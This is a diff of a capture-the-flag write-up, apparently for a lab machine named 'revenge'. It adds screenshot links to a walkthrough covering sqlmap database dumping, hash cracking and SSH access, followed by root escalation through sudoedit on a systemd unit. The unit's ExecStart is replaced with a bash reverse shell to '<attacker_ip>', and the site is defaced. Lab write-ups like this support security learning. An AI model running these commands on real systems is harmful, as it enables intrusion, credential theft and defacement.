@@ -37,11 +37,15 @@ gobuster dir -u http://<target_ip> -w /usr/share/wordlists/dirb/common.txt
 
 the /admin and /login pages were my initial attack vectors but after hours of manual and automated enumeration, i could not find any vulnerability. tried IDOR, SQLis, XSS aswell as failed SSRF attempts but nothing worked. 
 
-gave a sqlmap a spin to check whether i could find any databases. i tried to inject the "action" parameter in the /admin and /login field but both were unsuccessul. thats when i went back to the website to carry out some more manual enumeration.
+gave a sqlmap a spin to check whether i could find any databases. i tried to inject the "action" parameter in the /admin and /login field but both were unsuccessul.
+
+![failure](https://github.com/realatharva15/revenge_writeup/blob/main/images/IDORfail.png)
+
+thats when i went back to the website to carry out some more manual enumeration.
 
 at the /products directory, something unusual was found. 
 
-![products]()
+![products](https://github.com/realatharva15/revenge_writeup/blob/main/images/breakthrough.png)
 
 here the page was changing with a change in the sub-directories of /products and the pattern was predictable. this must be the actual attack vector.
 
@@ -50,13 +54,15 @@ here the page was changing with a change in the sub-directories of /products and
 ```bash
 sqlmap -u http://<target_ip>/products/1 --dbs --batch
 ```
-![databasebetter]()
+![databasebetter](https://github.com/realatharva15/revenge_writeup/blob/main/images/betterdatabasesqlmap.png)
 
 this revealed an entire database of the website and an interesting table was revealed which is named "duckyinc".
 
 ```bash
 sqlmap -u http://<target_ip>/products/1 --batch -D duckyinc --tables
 ```
+![tables](https://github.com/realatharva15/revenge_writeup/blob/main/images/duckyinc.png)
+
 this revealed all the tables present in the duckyinc database. lets now dump all the contents of these tables using the --dump flag instead of the --tables flag
 
 ```bash
@@ -67,7 +73,7 @@ sqlmap -u http://<target_ip>/products/1 --batch -D duckyinc --dump
 
 now we have the credentials of the users along with the system_users. the username is in plaintext while the passwords are hashed. lets use online as well as offline tools to identify the hash type. in the `users` table the flag1 is found. our primary target will be the `server-admin` . i used the online hash identifier and found the exact hash-type. 
 
-![hashidentifier]()
+![hashidentifier](https://github.com/realatharva15/revenge_writeup/blob/main/images/hashidentifier.png)
 
 lets use hashcat to crack the hash.
 
@@ -87,7 +93,7 @@ we have access to the ssh of the machine now. the `flag2` is present in the home
 ```bash 
 sudo -l
 ```
-![sudoprivileges]()
+![sudoprivileges](https://github.com/realatharva15/revenge_writeup/blob/main/images/sudoprivileges.png)
 
 i used AI to research about this type of privilege escalation and found out some key insights. 
 
@@ -100,7 +106,11 @@ using sudoedit we can make changes to the systemd service file. a systemd servic
 sudoedit /etc/systemd/system/duckyinc.service
 ```
 
-here as you can see changes are to be made only in the `User` and `ExecStart` placeholders. replace `flask-user` by `root` and replace the entire `ExecStart` value by `/bin/bash -c "bash -i >& /dev/tcp/<attacker_ip>/4444 0>&1"` . once this is done save the contents and close the editor.
+here as you can see changes are to be made only in the `User` and `ExecStart` placeholders. replace `flask-user` by `root` and replace the entire `ExecStart` value by `/bin/bash -c "bash -i >& /dev/tcp/<attacker_ip>/4444 0>&1"` . once this is done save the contents and close the editor. 
+
+the final file should look something like this:
+
+![systemd](https://github.com/realatharva15/revenge_writeup/blob/main/images/sudoedit.png)
 
 ```bash
 #make systemd aware of the changes
@@ -161,7 +171,7 @@ cat > /var/www/duckyinc/templates/index.html << 'EOF'
 EOF
 ```
 
-![defaced]()
+![defaced](https://github.com/realatharva15/revenge_writeup/blob/main/images/defacedwebsite.png)
 
 now lets check the `/root` directory to grab the flag3.txt. 
 
